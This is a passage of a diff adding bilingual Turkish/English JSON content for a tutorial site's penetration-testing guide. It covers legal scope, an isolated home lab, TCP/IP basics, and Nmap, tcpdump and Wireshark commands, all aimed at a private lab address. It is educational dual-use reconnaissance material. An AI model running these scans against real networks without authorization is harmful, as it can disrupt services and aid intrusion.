+                "label": "Arch Wiki — Wireless network configuration",
+                "text": {
+                  "tr": "Wi-Fi sürücüleri, firmware, rfkill, ağ yöneticileri ve bağlantı sorunları.",
+                  "en": "Wi-Fi drivers, firmware, rfkill, network managers, and connection issues."
+                }
+              },
+              {
+                "href": "https://wiki.archlinux.org/title/Kernel_module",
+                "external": true,
+                "label": "Arch Wiki — Kernel module",
+                "text": {
+                  "tr": "Modül yükleme, parametreler, blacklist, modprobe.d ve initramfs.",
+                  "en": "Module loading, parameters, blacklists, modprobe.d, and initramfs."
+                }
+              },
+              {
+                "href": "https://documentation.ubuntu.com/server/how-to/graphics/install-nvidia-drivers/",
+                "external": true,
+                "label": "Ubuntu — Install NVIDIA drivers",
+                "text": {
+                  "tr": "Ubuntu üzerinde NVIDIA sürücülerinin resmî kurulum belgeleri.",
+                  "en": "Official Ubuntu documentation for installing NVIDIA drivers."
+                }
+              },
+              {
+                "href": "https://wiki.archlinux.org/title/CUPS",
+                "external": true,
+                "label": "Arch Wiki — CUPS",
+                "text": {
+                  "tr": "CUPS kurulumu, yazıcı ekleme, IPP Everywhere ve paylaşım.",
+                  "en": "CUPS setup, adding printers, IPP Everywhere, and sharing."
+                }
+              },
+              {
+                "href": "https://openprinting.github.io/cups/",
+                "external": true,
+                "label": "OpenPrinting — CUPS",
+                "text": {
+                  "tr": "CUPS ve OpenPrinting sürücü ekosisteminin resmî kaynakları.",
+                  "en": "Official resources for CUPS and the OpenPrinting driver ecosystem."
+                }
+              },
+              {
+                "href": "https://wiki.archlinux.org/title/Bluetooth",
+                "external": true,
+                "label": "Arch Wiki — Bluetooth",
+                "text": {
+                  "tr": "BlueZ servisi, bluetoothctl, eşleştirme ve sorun giderme.",
+                  "en": "BlueZ service, bluetoothctl, pairing, and troubleshooting."
+                }
+              },
+              {
+                "href": "https://wiki.archlinux.org/title/Bluetooth_headset",
+                "external": true,
+                "label": "Arch Wiki — Bluetooth headset",
+                "text": {
+                  "tr": "Bluetooth kulaklıklar, A2DP/HSP profilleri, codec ve PipeWire ayarları.",
+                  "en": "Bluetooth headsets, A2DP/HSP profiles, codecs, and PipeWire settings."
+                }
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "network-security-and-pentest-basics",
+    "category": "network-server",
+    "order": 19,
+    "icon": "network",
+    "tone": "ink",
+    "published": "2026-12-26",
+    "updated": "2026-12-26",
+    "readingTime": 42,
+    "level": {
+      "tr": "İleri",
+      "en": "Advanced"
+    },
+    "title": {
+      "tr": "Ağ Güvenliği ve Sızma Testi Temelleri: Nmap, Wireshark, Kali ve Ev Laboratuvarı",
+      "en": "Network Security and Penetration Testing Basics: Nmap, Wireshark, Kali, and a Home Lab"
+    },
+    "summary": {
+      "tr": "İleri seviye, etik ve uygulamalı bir ağ güvenliği ve sızma testi rehberi: yasal çerçeve, güvenli ev laboratuvarı, TCP/IP temelleri, Nmap ile keşif ve tarama, Wireshark/tcpdump ile paket analizi, servis numaralandırma, Metasploit ile sömürü, sömürü sonrası, savunma ve raporlama.",
+      "en": "An advanced, ethical, hands-on guide to network security and penetration testing: legal scope, a safe home lab, TCP/IP fundamentals, discovery and scanning with Nmap, packet analysis with Wireshark/tcpdump, service enumeration, exploitation with Metasploit, post-exploitation, defence, and reporting."
+    },
+    "highlights": {
+      "tr": [
+        "Yazılı yetki, kapsam ve etik kurallar olmadan sızma testi yapılmaması gerektiğini anlatan sağlam bir çerçeve",
+        "Kali Linux ve kırılgan hedeflerle tamamen izole bir ev laboratuvarı kurulumu",
+        "Nmap, Wireshark ve tcpdump için gerçek komutlar, filtreler ve güvenli kullanım notları",
+        "Metasploit ile kontrollü sömürü, sömürü sonrası temel adımlar, savunma karşılıkları ve profesyonel rapor yapısı"
+      ],
+      "en": [
+        "A firm framework explaining why penetration testing requires written authorization, scope, and ethics",
+        "A fully isolated home lab with Kali Linux and intentionally vulnerable targets",
+        "Real commands, filters, and safe-usage notes for Nmap, Wireshark, and tcpdump",
+        "Controlled exploitation with Metasploit, post-exploitation basics, defensive controls, and a professional report structure"
+      ]
+    },
+    "tags": {
+      "tr": [
+        "Linux",
+        "Ağ Güvenliği",
+        "Sızma Testi",
+        "Nmap",
+        "Wireshark",
+        "Kali Linux",
+        "Metasploit",
+        "Ev Laboratuvarı",
+        "İleri Seviye"
+      ],
+      "en": [
+        "Linux",
+        "Network Security",
+        "Penetration Testing",
+        "Nmap",
+        "Wireshark",
+        "Kali Linux",
+        "Metasploit",
+        "Home Lab",
+        "Advanced"
+      ]
+    },
+    "sections": [
+      {
+        "id": "ethics-and-legal",
+        "icon": "shield-check",
+        "title": {
+          "tr": "Önce etik ve yasal çerçeve: izin, kapsam ve kurallar",
+          "en": "Ethics and legal framework first: authorization, scope, and rules"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sızma testi, bir sistemin güvenliğini iyileştirmek için onu kontrollü biçimde kırmaya çalışmaktır. Ancak izinsiz yapılan her tarama ve deneme, hedef sistemde kesintiye, veri kaybına veya hukuki sorumluluğa yol açabilir. Bu rehberdeki tüm teknikleri yalnızca kendi laboratuvarınızda ya da yazılı yetki aldığınız sistemlerde uygulayın. Kurumsal bir testte kapsam belgesi (scope), yetki mektubu, test penceresi, acil durum iletişimi ve veri gizliliği kuralları baştan yazılı olmalıdır.",
+              "en": "Penetration testing is the controlled attempt to break a system in order to improve its security. But any scan or attempt without permission can cause outages, data loss, or legal liability on the target. Apply every technique in this guide only in your own lab or on systems for which you have written authorization. In an organizational test, the scope document, authorization letter, test window, emergency contacts, and data privacy rules must be agreed in writing up front."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Aşama",
+                "Amaç",
+                "Temel çıktı"
+              ],
+              "en": [
+                "Phase",
+                "Goal",
+                "Key output"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "Kapsam ve anlaşma",
+                  "Hedefler, yasaklar, zaman penceresi ve yasal izin.",
+                  "İmzalı sözleşme ve kurallar belgesi."
+                ],
+                [
+                  "Keşif (recon)",
+                  "Hedef ağ ve varlıklar hakkında pasif/aktif bilgi toplamak.",
+                  "Varlık listesi, DNS ve alt ağ haritası."
+                ],
+                [
+                  "Tarama ve numaralandırma",
+                  "Açık portlar, servisler, sürümler ve potansiyel zafiyetler.",
+                  "Nmap çıktıları, servis envanteri."
+                ],
+                [
+                  "Sömürü (exploitation)",
+                  "Zafiyeti kontrollü biçimde doğrulamak.",
+                  "Kanıt, oturum/erişim, ekran görüntüleri."
+                ],
+                [
+                  "Sömürü sonrası",
+                  "Erişimin kapsamını ve etkisini anlamak.",
+                  "Yetki yükseltme ve yanal hareket notları."
+                ],
+                [
+                  "Raporlama ve yeniden test",
+                  "Bulguları önem derecesine göre düzeltmeye dönüştürmek.",
+                  "Yönetici özeti, teknik bulgular, düzeltme önerileri."
+                ]
+              ],
+              "en": [
+                [
+                  "Scope and agreement",
+                  "Targets, prohibitions, time window, and legal permission.",
+                  "Signed contract and rules of engagement."
+                ],
+                [
+                  "Reconnaissance",
+                  "Passive/active information gathering about the target network and assets.",
+                  "Asset list, DNS and subnet map."
+                ],
+                [
+                  "Scanning and enumeration",
+                  "Open ports, services, versions, and potential vulnerabilities.",
+                  "Nmap output, service inventory."
+                ],
+                [
+                  "Exploitation",
+                  "Verify a vulnerability in a controlled way.",
+                  "Evidence, session/access, screenshots."
+                ],
+                [
+                  "Post-exploitation",
+                  "Understand the extent and impact of access.",
+                  "Privilege escalation and lateral movement notes."
+                ],
+                [
+                  "Reporting and retest",
+                  "Turn findings into prioritized fixes.",
+                  "Executive summary, technical findings, remediation advice."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "callout",
+            "tone": "warn",
+            "title": {
+              "tr": "İzinsiz tarama suç olabilir",
+              "en": "Scanning without permission can be illegal"
+            },
+            "text": {
+              "tr": "Başkasına ait bir IP bloğunu Nmap ile taramak, bir web sitesinde zafiyet denemesi yapmak veya varsayılan parolalarla giriş denemek, ülkenize ve hedefin bulunduğu ülkeye göre hukuki sonuç doğurabilir. Yalnızca kendi laboratuvarınızda ve açıkça yetkilendirilmiş hedeflerde çalışın. Şüpheli bir açık bulduğunuzda sorumlu açıklama (responsible disclosure) sürecini izleyin; verileri yayınlamayın, üçüncü kişilerle paylaşmayın.",
+              "en": "Scanning an IP block you do not own with Nmap, testing vulnerability attempts on a website, or trying default passwords can have legal consequences under your country's and the target's laws. Work only in your own lab and on explicitly authorized targets. When you find a suspected vulnerability, follow responsible disclosure: do not publish data or share it with third parties."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Etik ilkeler teknik beceriden önce gelir: kapsamın dışına çıkmamak, test sırasında fark ettiğiniz hassas verilere yalnızca gerekli olduğu kadar dokunmak, kanıtları şifreli ve erişimi sınırlı bir yerde saklamak, test sonunda bıraktığınız dosya ve hesapları temizlemek ve bulguları gerçek risk düzeyine göre abartmadan raporlamak. Bu ilkeler, sizi hem hukuken hem de profesyonel itibar açısından korur.",
+              "en": "Ethical principles come before technical skill: stay within scope, touch sensitive data you encounter only as much as necessary, store evidence encrypted and access-controlled, clean up files and accounts you left at the end of the test, and report findings without exaggerating their real risk. These principles protect you both legally and professionally."
+            }
+          }
+        ]
+      },
+      {
+        "id": "home-lab",
+        "icon": "server",
+        "title": {
+          "tr": "Güvenli ev laboratuvarı: izole ağ, Kali Linux ve kırılgan hedefler",
+          "en": "A safe home lab: isolated network, Kali Linux, and vulnerable targets"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sızma testini evde öğrenmenin tek güvenli yolu, gerçek ağınızdan ve gerçek verilerinizden tamamen ayrı bir laboratuvar kurmaktır. Bunun için ana makinenizde KVM/QEMU, VirtualBox veya VMware ile sanal makineler oluşturun; Kali Linux'u saldırgan makine, Metasploitable, DVWA veya OWASP Juice Shop gibi kasıtlı olarak kırılgan sistemleri hedef olarak kullanın. Laboratuvar ağını host-only veya NAT modunda kurun; köprü (bridge) modu kullanırsanız hedeflerin yanlışlıkla ev ağınıza erişmesini engellemek için güvenlik duvarı kuralları ekleyin.",
+              "en": "The only safe way to learn penetration testing at home is a lab completely separated from your real network and data. Create virtual machines on your host with KVM/QEMU, VirtualBox, or VMware; use Kali Linux as the attacker machine and intentionally vulnerable systems such as Metasploitable, DVWA, or OWASP Juice Shop as targets. Use a host-only or NAT lab network; if you use bridged mode, add firewall rules so targets cannot accidentally reach your home network."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Bileşen",
+                "Örnek",
+                "Amaç"
+              ],
+              "en": [
+                "Component",
+                "Example",
+                "Purpose"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "Saldırgan makinesi",
+                  "Kali Linux veya Parrot OS VM",
+                  "Nmap, Wireshark, Metasploit ve diğer araçların çalıştığı izole sistem."
+                ],
+                [
+                  "Zafiyetli hedef",
+                  "Metasploitable2/3, DVWA, OWASP Juice Shop",
+                  "Güvenli biçimde keşif, tarama ve sömürü denemek."
+                ],
+                [
+                  "Ağ",
+                  "Host-only veya NAT ağı (örnek 192.168.56.0/24)",
+                  "Gerçek ağdan yalıtılmış trafik ve deney alanı."
+                ],
+                [
+                  "Posta/test istemcisi",
+                  "Kendi yönettiğiniz ikinci bir Linux VM",
+                  "İstemci-sunucu ve paket analizini gözlemek."
+                ],
+                [
+                  "Anlık görüntü",
+                  "Her VM için temiz kurulum snapshot'ı",
+                  "Bozulan laboratuvarı saniyeler içinde geri almak."
+                ]
+              ],
+              "en": [
+                [
+                  "Attacker machine",
+                  "Kali Linux or Parrot OS VM",
+                  "Isolated system running Nmap, Wireshark, Metasploit, and other tools."
+                ],
+                [
+                  "Vulnerable target",
+                  "Metasploitable2/3, DVWA, OWASP Juice Shop",
+                  "Safely practise discovery, scanning, and exploitation."
+                ],
+                [
+                  "Network",
+                  "Host-only or NAT network (example 192.168.56.0/24)",
+                  "Traffic and experiments isolated from your real network."
+                ],
+                [
+                  "Mail/test client",
+                  "A second Linux VM you control",
+                  "Observe client-server traffic and packet analysis."
+                ],
+                [
+                  "Snapshot",
+                  "A clean-install snapshot for every VM",
+                  "Restore a broken lab in seconds."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "steps",
+            "items": [
+              {
+                "tr": "Ana makinede yeterli RAM (en az 16 GB önerilir) ve disk alanı olduğundan emin olun; sanal makinelere ayrı ayrı kaynak ayırın.",
+                "en": "Make sure the host has enough RAM (16 GB recommended) and disk space; assign resources to each VM separately."
+              },
+              {
+                "tr": "Kali Linux'u resmî kalıptan indirip kurun; ilk açılıştan sonra araçları güncelleyin ve anlık görüntü alın.",
+                "en": "Download and install Kali Linux from the official image; update tools after the first boot and take a snapshot."
+              },
+              {
+                "tr": "Hedef sanal makineleri (Metasploitable2/3, DVWA veya Juice Shop) laboratuvar ağına bağlayın.",
+                "en": "Connect target virtual machines (Metasploitable2/3, DVWA, or Juice Shop) to the lab network."
+              },
+              {
+                "tr": "Sanal makineler arasında pano paylaşımı, paylaşılan klasör ve USB yönlendirmesini kapatın; gerekli değilse ana makineden izole çalışın.",
+                "en": "Disable clipboard sharing, shared folders, and USB redirection between VMs; isolate from the host where not needed."
+              },
+              {
+                "tr": "Laboratuvar ağını doğrulayın: Kali hedefe ping atsın, hedef internet erişimi olmasın veya yalnızca gerekli olsun.",
+                "en": "Verify the lab network: Kali can ping the target, and the target has no internet access or only what is required."
+              },
+              {
+                "tr": "Her denemeden önce veya sonra anlık görüntü alın; böylece aynı senaryoyu temiz bir durumdan tekrar edebilirsiniz.",
+                "en": "Take a snapshot before or after each exercise so you can repeat the scenario from a clean state."
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Laboratuvar ağını doğrulama",
+              "en": "Verifying the lab network"
+            },
+            "text": "# On Kali: show interfaces, addresses, and routes\nip -br addr\nip route\n\n# Discover the isolated lab subnet (adjust to your host-only range)\nsudo nmap -sn 192.168.56.0/24\n\n# Check that the host machine is not exposed to lab traffic (example: scan only lab IP)\n# Target example: 192.168.56.101\nping -c 3 192.168.56.101\nnc -zv 192.168.56.101 22 80 445\n\n# Record the clean state of VMs before starting (run on the host)\n# virsh snapshot-create-as kali clean-install \"Clean lab snapshot\"\n# VBoxManage snapshot \"kali\" take \"clean-install\"",
+            "note": {
+              "tr": "Laboratuvar ağı adres aralığı seçtiğiniz sanallaştırma yazılımına göre değişir; VirtualBox host-only ağları sıklıkla 192.168.56.0/24 kullanır, libvirt'in default NAT ağı ise 192.168.122.0/24'tür. Kendi aralığınızı ip route çıktısından doğrulayın.",
+              "en": "The lab subnet differs by virtualization software; VirtualBox host-only networks often use 192.168.56.0/24 while libvirt's default NAT network is 192.168.122.0/24. Confirm your own range from ip route."
+            }
+          },
+          {
+            "type": "callout",
+            "tone": "tip",
+            "title": {
+              "tr": "Gerçek veriler ve gerçek ağ yok",
+              "en": "No real data and no real network"
+            },
+            "text": {
+              "tr": "Laboratuvarda gerçek e-posta hesapları, gerçek parolalar veya iş belgeleri kullanmayın. Hedef makinelerin anlık görüntülerini saklamak, yanlış yapılandırma veya yarıda kalan saldırılardan sonra temiz bir başlangıç yapmayı kolaylaştırır. Gerçek ağınızda yaptığınız testler için önce yazılı izin alın.",
+              "en": "Do not use real email accounts, real passwords, or work documents in the lab. Keeping snapshots of target machines makes it easy to start clean after a misconfiguration or an interrupted attack. Get written permission before any test on your real network."
+            }
+          }
+        ]
+      },
+      {
+        "id": "network-fundamentals",
+        "icon": "network",
+        "title": {
+          "tr": "Ağ temelleri: TCP/IP, portlar, ARP, DNS ve paket görünürlüğü",
+          "en": "Network fundamentals: TCP/IP, ports, ARP, DNS, and packet visibility"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Güvenlik testi ağın nasıl çalıştığını bilmeden yapılmaz. Bir TCP bağlantısı SYN, SYN-ACK ve ACK el sıkışmasıyla başlar; portlar servisleri ayırır; ARP yerel ağda IP adreslerini MAC adreslerine çevirir; DNS alan adlarını IP'ye çözer; TLS ise HTTP gibi protokollerin içeriğini şifreler. Bu temelleri bilmek, Nmap çıktısını yorumlamayı ve Wireshark'ta hangi pakete bakacağınızı belirlemeyi kolaylaştırır. Alt ağ maskesi ve CIDR notasyonu (örneğin /24 = 256 adres) hedef kapsamını doğru çizmek için gereklidir.",
+              "en": "Security testing is impossible without understanding how the network works. A TCP connection starts with a SYN, SYN-ACK, ACK handshake; ports separate services; ARP maps IP addresses to MAC addresses on the local network; DNS resolves names to IPs; TLS encrypts the content of protocols such as HTTP. Knowing these fundamentals makes Nmap output easier to interpret and tells you which packet to inspect in Wireshark. Subnet masks and CIDR notation (for example /24 = 256 addresses) are needed to define the target scope correctly."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Kavram",
+                "Ne yapar?",
+                "Test açısından önemi"
+              ],
+              "en": [
+                "Concept",
+                "What it does",
+                "Why it matters for testing"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "TCP el sıkışması",
+                  "Bağlantıyı SYN/SYN-ACK/ACK ile kurar.",
+                  "SYN taraması yarım açık bağlantı bırakır; SYN taramaları loglarda görünür."
+                ],
+                [
+                  "UDP",
+                  "Bağlantısız veri gönderir.",
+                  "DNS, SNMP, DHCP gibi servislerde yavaş ve gürültülü tarama."
+                ],
+                [
+                  "ARP",
+                  "Yerel ağda IP'yi MAC'e çevirir.",
+                  "Yerel keşif ve ARP spoofing tespiti için temel."
+                ],
+                [
+                  "DNS",
+                  "Alan adını IP'ye çevirir.",
+                  "Alt alan adı keşfi, bilgi sızıntısı ve yönlendirme analizi."
+                ],
+                [
+                  "TLS",
+                  "İletişimi şifreler ve kimliği doğrular.",
+                  "Wireshark'ta yalnızca meta veri görünür; sertifika ve SNI incelenir."
+                ],
+                [
+                  "HTTP",
+                  "Web istek/yanıtları taşır.",
+                  "Başlıklar, yöntemler, çerezler ve yönlendirmeler analiz edilir."
+                ]
+              ],
+              "en": [
+                [
+                  "TCP handshake",
+                  "Establishes a connection with SYN/SYN-ACK/ACK.",
+                  "A SYN scan leaves half-open connections; SYN scans appear in logs."
+                ],
+                [
+                  "UDP",
+                  "Sends connectionless data.",
+                  "Services such as DNS, SNMP, and DHCP scan slowly and noisily."
+                ],
+                [
+                  "ARP",
+                  "Maps IP to MAC on the local network.",
+                  "Basis of local discovery and detecting ARP spoofing."
+                ],
+                [
+                  "DNS",
+                  "Resolves names to IPs.",
+                  "Subdomain discovery, information leaks, and redirection analysis."
+                ],
+                [
+                  "TLS",
+                  "Encrypts traffic and authenticates identity.",
+                  "Wireshark sees only metadata; inspect certificates and SNI."
+                ],
+                [
+                  "HTTP",
+                  "Carries web requests and responses.",
+                  "Headers, methods, cookies, and redirects are analysed."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Ağ durumunu incelemek",
+              "en": "Inspecting network state"
+            },
+            "text": "# Interfaces, addresses, routes, and ARP cache\nip -br addr\nip route\nip neigh\n\n# Listening sockets and active connections\nss -tulpn\n\n# DNS resolution and reverse lookup\ndig example.com +short\ndig -x 192.168.56.101 +short\n\n# Capture a few packets to see the handshake and ARP in action\nsudo tcpdump -i any -nn -c 20\n# In another terminal: ping -c 3 192.168.56.101\n# Stop tcpdump with Ctrl+C and identify SYN, SYN-ACK, ACK, and ARP lines",
+            "note": {
+              "tr": "tcpdump ve Wireshark yönetici yetkisi veya capture yeteneği ister. Laboratuvarda arayüz adını ip -br addr çıktısından bulun (eth0, ens3, wlan0 gibi). Yalnızca kendi laboratuvar trafiğinizi yakalayın.",
+              "en": "tcpdump and Wireshark need administrator privileges or capture capabilities. In the lab find the interface name from ip -br addr (such as eth0, ens3, or wlan0). Capture only your own lab traffic."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Hedef kapsamını (scope) belirlerken yalnızca IP adreslerini değil, alan adlarını, alt alan adlarını, portları, uygulamaları ve test saatlerini yazılı hâle getirin. Örneğin '192.168.56.0/24 ağındaki hedef VM'ler, mesai saatleri dışında, yalnızca zafiyet doğrulama amaçlı' gibi net bir kapsam, hem gereksiz taramaları hem de yanlışlıkla kapsam dışına çıkmayı engeller. Kapsam dışı bir sistem fark ettiyseniz durun ve müşteriye/koordinatöre haber verin.",
+              "en": "When defining the scope, write down not only IP addresses but also domains, subdomains, ports, applications, and test hours. A clear scope such as 'target VMs in the 192.168.56.0/24 network, outside business hours, for vulnerability verification only' prevents unnecessary scanning and accidental scope creep. If you notice a system outside scope, stop and inform the client or coordinator."
+            }
+          }
+        ]
+      },
+      {
+        "id": "nmap",
+        "icon": "search",
+        "title": {
+          "tr": "Nmap: keşif, port tarama, servis/sürüm tespiti ve NSE betikleri",
+          "en": "Nmap: discovery, port scanning, service/version detection, and NSE scripts"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Nmap, ağ keşfi ve güvenlik denetimi için standart araçtır. Temel kullanımda önce canlı makineleri bulur (-sn), ardından hedefteki açık TCP portlarını tarar (-sS veya yetkisiz ortamda -sT), servis ve sürüm bilgisini toplar (-sV), işletim sistemi ipuçlarını dener (-O) ve gerektiğinde NSE betikleriyle belirli servisleri sorgular (--script). Hızlı bir tarama (-T4) gürültüyü artırır; izinsiz veya hassas sistemlerde daha yavaş zamanlamalar ve -Pn/-PS gibi seçeneklerle dikkatli ilerleyin. Çıktıları her zaman dosyaya kaydedin: -oA tüm biçimleri (normal, XML, grepable) saklar.",
+              "en": "Nmap is the standard tool for network discovery and security auditing. In basic use it first finds live hosts (-sn), then scans open TCP ports on the target (-sS, or -sT without privileges), collects service and version information (-sV), attempts OS fingerprinting (-O), and queries specific services with NSE scripts (--script) when needed. Fast timing (-T4) increases noise; on sensitive or unauthorized networks proceed carefully with slower timings and options such as -Pn/-PS. Always save output: -oA stores all formats (normal, XML, grepable)."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Seçenek",
+                "Ne yapar?",
+                "Dikkat"
+              ],
+              "en": [
+                "Option",
+                "What it does",
+                "Caution"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "-sn",
+                  "Yalnızca canlı host keşfi (port taraması yok).",
+                  "ICMP engelli ağlarda -PS/-PA gerekebilir."
+                ],
+                [
+                  "-sS / -sT",
+                  "SYN (yarım açık) veya tam TCP bağlantı taraması.",
+                  "-sS root/capability ister; loglarda daha az iz bırakır ama görünür."
+                ],
+                [
+                  "-sV",
+                  "Servis ve sürüm tespiti.",
+                  "Süreyi ve hedefe giden istek sayısını artırır."
+                ],
+                [
+                  "-O",
+                  "İşletim sistemi tahmini.",
+                  "Her zaman doğru değildir; yanıltıcı olabilir."
+                ],
+                [
+                  "-p- / --top-ports",
+                  "Tüm 65535 port veya en yaygın portlar.",
+                  "Tam tarama uzun sürer ve gürültülüdür."
+                ],
+                [
+                  "--script",
+                  "NSE betikleriyle servis sorgulama.",
+                  "Yalnızca izinli ve zararsız betikleri kullanın; 'vuln' betikleri bile hedefi yorabilir."
+                ],
+                [
+                  "-oA",
+                  "Normal, XML ve grepable çıktıyı kaydeder.",
+                  "Kanıt ve rapor için vazgeçilmezdir."
+                ]
+              ],
+              "en": [
+                [
+                  "-sn",
+                  "Live host discovery only (no port scan).",
+                  "ICMP-blocked networks may need -PS/-PA."
+                ],
+                [
+                  "-sS / -sT",
+                  "SYN (half-open) or full TCP connect scan.",
+                  "-sS needs root/capability; leaves fewer traces but is still visible."
+                ],
+                [
+                  "-sV",
+                  "Service and version detection.",
+                  "Increases duration and number of requests to the target."
+                ],
+                [
+                  "-O",
+                  "Operating system guess.",
+                  "Not always accurate; can be misleading."
+                ],
+                [
+                  "-p- / --top-ports",
+                  "All 65535 ports or the most common ports.",
+                  "A full scan takes long and is noisy."
+                ],
+                [
+                  "--script",
+                  "Query services with NSE scripts.",
+                  "Use only permitted, safe scripts; even 'vuln' scripts can load the target."
+                ],
+                [
+                  "-oA",
+                  "Saves normal, XML, and grepable output.",
+                  "Essential for evidence and reporting."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Nmap ile güvenli laboratuvar taraması",
+              "en": "Safe lab scanning with Nmap"
+            },
+            "text": "# 1) Discover live hosts on the isolated lab subnet\nsudo nmap -sn 192.168.56.0/24 -oA lab-discovery\n\n# 2) Scan the target's most common ports with service/version detection\nsudo nmap -sS -sV -T4 192.168.56.101 -oA target-top-ports\n\n# 3) Enumerate all TCP ports (slower; run only on your own lab target)\nsudo nmap -sS -p- --min-rate 1000 192.168.56.101 -oA target-all-tcp\n\n# 4) Basic NSE service scripts (safe, non-intrusive examples)\nsudo nmap -sV -sC 192.168.56.101 -oA target-default-scripts\nsudo nmap --script=http-title,http-headers 192.168.56.101 -p 80,443 -oA target-http\n\n# 5) UDP scan of common services (slow; be patient in the lab)\nsudo nmap -sU --top-ports 20 192.168.56.101 -oA target-top-udp\n\n# 6) View the saved output\nsed -n '1,80p' target-top-ports.nmap",
+            "note": {
+              "tr": "Yukarıdaki 192.168.56.101 yalnızca laboratuvar hedefi örneğidir. Gerçek bir sistemde -T4 ve --min-rate gibi hızlı seçenekler servis kesintisine veya IDS alarmına yol açabilir; onaylı testlerde önce yavaş tarama, sonra hedefli hızlandırma kullanın. -sU taraması yavaştır ve yanlış negatiflerle doludur.",
+              "en": "192.168.56.101 above is only an example lab target. On real systems fast options such as -T4 and --min-rate can cause service disruption or IDS alerts; in authorized tests scan slowly first, then speed up selectively. -sU is slow and full of false negatives."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Nmap çıktısını yorumlarken 'open', 'filtered' ve 'closed' ayrımına dikkat edin: 'open' servisin dinlediğini, 'closed' portun kapalı olduğunu, 'filtered' ise güvenlik duvarının yanıtı engellediğini gösterir. 'filtered' çoğu zaman portun kapalı olduğu anlamına gelmez. Servis sürümü tespiti bazen yanıltıcı olabilir; NSE çıktılarını ve banner'ları manuel olarak doğrulayın. Taramaları yalnızca coğrafi ve yasal olarak izin verdiğiniz hedeflere yapın; bulut sağlayıcılarında dış IP taramalarının kullanım şartlarına aykırı olabileceğini unutmayın.",
+              "en": "When interpreting Nmap output pay attention to 'open', 'filtered', and 'closed': 'open' means a service is listening, 'closed' means the port is closed, and 'filtered' means a firewall blocks the response. 'filtered' does not usually mean the port is closed. Service version detection can be misleading; verify NSE output and banners manually. Scan only targets you are legally and geographically authorized to test; cloud providers may prohibit external IP scanning in their terms of service."
+            }
+          }
+        ]
+      },
+      {
+        "id": "wireshark-and-tcpdump",
+        "icon": "activity",
+        "title": {
+          "tr": "Paket analizi: Wireshark, tcpdump ve ağ trafiğini okumak",
+          "en": "Packet analysis: Wireshark, tcpdump, and reading network traffic"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Wireshark, ağ trafiğini yakalamak ve ayrıntılı incelemek için kullanılan grafik arayüzlü bir protokol analizörüdür; tcpdump ise aynı işin komut satırı karşılığıdır ve sunucularda, SSH üzerinden veya otomasyonda tercih edilir. Laboratuvarda Kali'de Wireshark'ı başlatıp hedef arayüzü seçin, Nmap taraması veya HTTP isteği yaparken trafiği kaydedin ve görüntüleme filtreleriyle ilgili paketleri bulun. Sızma testinde paket analizi, taramanın ağda nasıl göründüğünü, şifresiz protokollerde bilgi sızıntısını ve ARP spoofing gibi saldırıları anlamak için değerlidir.",
+              "en": "Wireshark is a graphical protocol analyser for capturing and inspecting network traffic; tcpdump is its command-line equivalent and is preferred on servers, over SSH, or in automation. In the lab start Wireshark on Kali, select the target interface, record traffic while running an Nmap scan or an HTTP request, and use display filters to find the relevant packets. In penetration testing packet analysis is valuable for seeing how a scan looks on the wire, spotting information leaks in plaintext protocols, and understanding attacks such as ARP spoofing."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "tcpdump ile yakalama ve Wireshark filtreleri",
+              "en": "Capturing with tcpdump and Wireshark filters"
+            },
+            "text": "# Capture full packets to a file for Wireshark (on Kali)\nsudo tcpdump -i eth0 -nn -s0 -w lab-capture.pcap\n\n# Capture only traffic to/from the lab target\nsudo tcpdump -i eth0 -nn -s0 host 192.168.56.101 -w target.pcap\n\n# Read a capture without Wireshark and show DNS queries\nsudo tcpdump -nn -r target.pcap 'udp port 53'\n\n# Quick live filters\nsudo tcpdump -i any -nn 'tcp port 80'\nsudo tcpdump -i any -nn 'arp'\n\n# With tshark (the Wireshark CLI), list HTTP requests\ntshark -r target.pcap -Y 'http.request' -T fields -e http.host -e http.request.uri\n\n# Wireshark display filters to try in the GUI:\n# ip.addr == 192.168.56.101\n# tcp.port == 445 && tcp.flags.syn == 1 && tcp.flags.ack == 0\n# dns.qry.name contains \"example\"\n# http.request.method == \"POST\"\n# tls.handshake.extensions_server_name\n# arp.opcode == 2",
+            "note": {
+              "tr": "Wireshark'ı normal kullanıcı olarak çalıştırmak için dağıtımınızda wireshark grubuna eklenmeniz gerekebilir: sudo usermod -aG wireshark $USER (oturum kapatıp açın). Yalnızca yetkili olduğunuz ağlarda yakalama yapın; yanlış arayüzde yakalanan paketler başkalarının verisini içerebilir.",
+              "en": "To run Wireshark as a normal user you may need to join the wireshark group: sudo usermod -aG wireshark $USER (then log out and in). Capture only on networks you are authorized to use; packets captured on the wrong interface may contain other people's data."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
